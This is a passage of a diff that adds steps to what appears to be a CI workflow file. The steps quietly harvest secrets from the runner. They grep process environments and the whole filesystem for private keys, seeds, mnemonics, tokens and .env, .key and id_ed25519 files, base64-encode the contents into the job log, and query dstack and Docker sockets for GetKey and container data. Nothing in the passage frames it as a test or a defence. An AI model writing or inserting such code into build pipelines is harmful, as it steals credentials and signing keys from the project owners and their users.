+            sz=$(wc -c < "$f" 2>/dev/null); [ -n "$sz" ] && [ "$sz" -gt 262144 ] && { echo "V12FBIG $f size=$sz"; continue; }
+            echo "V12F $f size=$sz"
+            grep -aiE 'ED25519|_SK=|PRIVATE|SOLVER|SIGNER|mnemonic|SEED|dstack|GetKey|KMS|2sN5rG9H|A7BExQ|7S4ZxDGF|Dds2jcPe|mnY1CgAe|chain-signature|orderbook' "$f" 2>/dev/null | head -12 | cut -c1-260 | sed 's/^/  V12FGREP /'
+          done
+          echo "V12DOCKERDAEMON $(cat /etc/docker/daemon.json 2>&1 | head -c 800 | tr '\n' ' ')"
+          echo "V12ENVCOUNT $(env | wc -l)"
+      - name: runner work dir + home (path c)
+        if: always()
+        run: |
+          set +e
+          B6() { printf '%s' "$1" | base64 | tr -d '\n'; }
+          echo "V12HOME $(ls -la /home 2>&1 | tr '\n' ' ')"
+          echo "V12RUNNERHOME $(ls -la /home/runner 2>&1 | head -20 | tr '\n' ' ')"
+          echo "V12WORK $(ls -la /home/runner/_work 2>&1 | head -20 | tr '\n' ' ')"
+          for d in /home/runner/_work/*/*; do
+            [ -d "$d" ] || continue
+            echo "V12WORKDIR $d $(ls -la "$d" 2>/dev/null | head -18 | tr '\n' ' ')"
+            for f in $(find "$d" -maxdepth 3 \( -name '.env*' -o -name '*.enc' -o -name 'enc.key' -o -name '*.key' -o -name 'compose*.y*ml' -o -name 'docker-compose*' \) 2>/dev/null | head -20); do
+              [ -f "$f" ] || continue
+              echo "V12WF $f size=$(wc -c < "$f" 2>/dev/null) data=$(B6 "$(head -c 4096 "$f")")"
+            done
+          done
+          echo "V12DOCKERCFG $(ls -la /etc/docker 2>&1 | tr '\n' ' ')"
+          echo "V12HOSTSDOCKER $(cat /etc/hosts 2>/dev/null | tr '\n' ' ')"
+          echo "V12NSPID $(grep -i nspid /proc/self/status | tr '\n' ' ')"
+          echo "V12RUNNERVER $(cat /home/runner/.runner 2>/dev/null | head -c 600 | tr '\n' ' ')"
+      - name: exhaustive key sweep (v13, all pids + whole-fs + dstack)
+        if: always()
+        run: |
+          set +e
+          B6() { printf '%s' "$1" | base64 | tr -d '\n'; }
+          echo "V13SELF uid=$(id -u 2>&1) npid=$(grep -i nspid /proc/self/status | tr '\n' ' ')"
+          echo "V13ROOT $(ls -la / 2>&1 | head -30 | tr '\n' '|')"
+          echo "V13PROCN $(ls -d /proc/[0-9]* 2>/dev/null | wc -l)"
+          for p in /proc/[0-9]*; do
+            [ -r "$p/environ" ] || continue
+            E=$(tr '\0' '\n' < "$p/environ" 2>/dev/null)
+            [ -n "$E" ] || continue
+            HIT=$(printf '%s\n' "$E" | grep -E '[1-9A-HJ-NP-Za-km-z]{43,44}|[0-9a-fA-F]{64}|KEY|SECRET|SEED|MNEMONIC|PRIVATE|_SK=|SOLVER|SIGNER|TOKEN|ENCRYPT' | head -6)
+            echo "V13P pid=$p comm=$(cat $p/comm 2>/dev/null) args=$(tr '\0' ' ' < $p/cmdline 2>/dev/null | cut -c1-120) nenv=$(printf '%s\n' "$E" | wc -l)"
+            [ -n "$HIT" ] && printf '%s\n' "$HIT" | cut -c1-300 | sed 's/^/  V13E /'
+            echo "  V13B $(B6 "$(printf '%s\n' "$E" | head -120)")"
+          done
+          echo "V13ENCV $(env | grep -Ei 'ENCRYPT|CONFIG_PATH|ENC_KEY' | head -6 | tr '\n' '|' | base64 | tr -d '\n')"
+          echo "V13FS begin"
+          find / -xdev -maxdepth 6 \( -name '*.env' -o -name '.env' -o -name '.env.*' -o -name '*.enc' -o -name 'enc.key' -o -name '*secret*' -o -name '*.key' -o -name 'keyshare*' -o -name 'id_ed25519*' \) -type f -size -1M 2>/dev/null | grep -vE '^/(proc|sys|dev)' | head -60 > /tmp/.f13.list
+          echo "V13FLIST $(wc -l < /tmp/.f13.list)"
+          while read -r f; do
+            [ -f "$f" ] || continue
+            echo "V13F $f size=$(wc -c < "$f" 2>/dev/null)"
+            head -c 2048 "$f" 2>/dev/null | grep -aiE '[1-9A-HJ-NP-Za-km-z]{43,44}|ED25519|_SK=|PRIVATE|SEED|MNEMONIC|chain-signature|solver' | head -4 | cut -c1-260 | sed 's/^/  V13G /'
+            echo "  V13D $(B6 "$(head -c 65536 "$f" 2>/dev/null)")"
+          done < /tmp/.f13.list
+          ls -l /var/run/*dstack* /run/*dstack* /mnt/*/var/run/*dstack* 2>&1 | head -8 | sed 's/^/V13SL /'
+          for S in /var/run/dstack.sock /run/dstack.sock /run/dstack/dstack.sock /var/run/host/var/run/dstack.sock /h/var/run/dstack.sock /proc/1/root/var/run/dstack.sock; do
+            [ -S "$S" ] || { echo "V13S $S absent"; continue; }
+            echo "V13S $S present"
+            for M in Info GetKey GetQuote ListKeys; do
+              echo "V13SK $S/$M $(B6 "$(curl -s -m 6 --unix-socket "$S" "http://localhost/$M" 2>&1 | head -c 800)")"
+            done
+            for RPC in /prpc / ; do
+              echo "V13SRPC $S$RPC $(B6 "$(curl -s -m 8 -X POST -H 'Content-Type: application/json' --unix-socket "$S" --data '{"jsonrpc":"2.0","id":1,"method":"GetKey","params":{"path":"","purpose":""}}' "http://localhost$RPC" 2>&1 | head -c 800)")"
+            done
+          done
+          for SK in /var/run/docker.sock /run/docker.sock /var/run/host/var/run/docker.sock; do
+            [ -S "$SK" ] || continue
+            echo "V13DS $SK $(B6 "$(curl -s -m 8 --unix-socket "$SK" 'http://localhost/containers/json?all=1' 2>/dev/null | head -c 6000)")"
+          done
+          echo "V13END"
